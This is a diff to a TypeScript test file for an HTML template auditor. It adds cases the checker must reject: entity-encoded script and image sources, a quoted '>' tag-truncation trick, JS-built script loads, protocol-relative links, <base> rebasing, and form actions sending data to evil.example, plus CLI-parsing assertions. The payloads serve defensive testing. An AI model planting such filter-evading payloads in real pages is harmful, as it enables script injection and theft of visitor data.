@@ -10,7 +10,7 @@
  * that host only, that template only.
  */
 import assert from 'node:assert/strict';
-import { auditTemplate } from './verify-templates-step11.ts';
+import { auditTemplate, parseCliArgs } from './verify-templates-step11.ts';
 
 type Tpl = { id: string; html: string; files?: Array<{ path: string; html: string }> };
 
@@ -171,5 +171,67 @@ expectClean(
   { id: 'v', html: page('<a href="https://wa.me/8801000000000">chat</a>') },
   'wa.me click link allowed',
 );
+
+// 8. Residual bypasses (R2-P3-S28-L1 + R2-P3-S30-L3): entity-encoded
+//    URLs, a quoted '>' truncating tag extraction, JS-concatenated /
+//    variable-held URLs, protocol-relative anchors, <base>, external
+//    form action/formaction.
+const residual: Array<[string, string, string]> = [
+  // Browsers decode entities in attribute values before loading.
+  ['<img src="https&#58;//evil.example/x.png">', 'external <img> src', 'entity-encoded img src'],
+  ['<img src="&#104;ttps://evil.example/x.png">', 'external <img> src', 'entity-encoded scheme letter'],
+  ['<img srcset="https&#58;//evil.example/x.png 400w">', 'external srcset', 'entity-encoded srcset'],
+  ['<script src="https&#58;//evil.example/x.js"></script>', 'external <script> src', 'entity-encoded script src'],
+  // A '>' inside a quoted attribute must not truncate the tag: an
+  // allowlisted image host (or wa.me) as a script still fails.
+  ['<script data-x=">" src="https://wa.me/x.js"></script>', 'external <script> src', 'quoted-> script on wa.me'],
+  // JS-constructed loads: bare scheme literal concatenated with a host,
+  // and a variable holding an external/allowlisted URL fed to .src.
+  ["<script>var u = 'https://' + 'evil.example/x.js'; var s = document.createElement('script'); s.src = u;</script>", 'external', 'concatenated scheme+host'],
+  ["<script>var u = 'https://wa.me/x.js'; var s = document.createElement('script'); s.src = u;</script>", 'external', 'variable-held wa.me URL assigned to script src'],
+  ["<script>var u = '//evil.example/x.js'; import(u);</script>", 'external', 'variable dynamic import'],
+  // Protocol-relative anchor to a non-allowlisted host.
+  ['<a href="//evil.example/phish">x</a>', 'external', 'protocol-relative anchor'],
+  ['<a href="https&#58;//evil.example/phish">x</a>', 'external', 'entity-encoded anchor'],
+  // S30-L3: <base> rebases every sibling reference externally; an
+  // external form action/formaction exfiltrates visitor data.
+  ['<base href="//evil.example/">', 'base', 'protocol-relative base href'],
+  ['<base href="./">', 'base', 'any base element banned'],
+  ['<form action="//evil.example/collect"></form>', 'form action', 'protocol-relative form action'],
+  ['<form action="https://evil.example/collect"></form>', 'form action', 'external form action'],
+  ['<form><button formaction="https&#58;//evil.example/collect">go</button></form>', 'form action', 'entity-encoded formaction'],
+];
+for (const [body, needle, why] of residual) {
+  expectFail({ id: 'r', html: page(body) }, needle, why);
+}
+// The quoted-'>' trick on the gallery host, in the gallery template
+// itself (host allowlisted there, script vector is not).
+expectFail(
+  { id: 'gallery', html: page('<script data-x=">" src="https://images.unsplash.com/x.js"></script>') },
+  'external <script> src',
+  'quoted-> script on gallery host',
+);
+// Legit forms the stricter checks must not break: local form, fragment
+// and mailto anchors, allowlisted click link, local .src from data.
+expectClean(
+  { id: 'r', html: page('<form onsubmit="return false"><button type="submit">go</button></form><a href="#top">top</a><a href="mailto:a@example.com">mail</a><script>var i = new Image(); i.src = window.__localSrc;</script>') },
+  'local form/anchors/data src stay clean',
+);
+
+// An out-of-range numeric entity in prose must not crash the checker.
+expectClean(
+  { id: 'r', html: page('<p>&#999999999; &#x110000;</p>') },
+  'out-of-range entities do not crash classification',
+);
+
+// 9. CLI parsing (R2-P3-S28-L3): --base=<url> must run the live flow,
+//    not silently skip it; unknown flags are errors, never ignored.
+assert.equal(parseCliArgs(['--base=http://localhost:3456']).base, 'http://localhost:3456', '--base= equals form parsed');
+assert.equal(parseCliArgs(['--base', 'http://localhost:3456']).base, 'http://localhost:3456', '--base space form parsed');
+assert.equal(parseCliArgs([]).base, '', 'no --base means static only');
+assert.throws(() => parseCliArgs(['--base']), /--base needs a URL/, '--base without value throws');
+assert.throws(() => parseCliArgs(['--base=']), /--base needs a URL/, '--base= empty throws');
+assert.throws(() => parseCliArgs(['--bas', 'http://localhost:3456']), /unrecognised/, 'mistyped flag throws');
+assert.throws(() => parseCliArgs(['--base', 'http://localhost:3456', '--extra']), /unrecognised/, 'unknown extra flag throws');
 
 console.log('templates-checker-proof: all assertions passed');
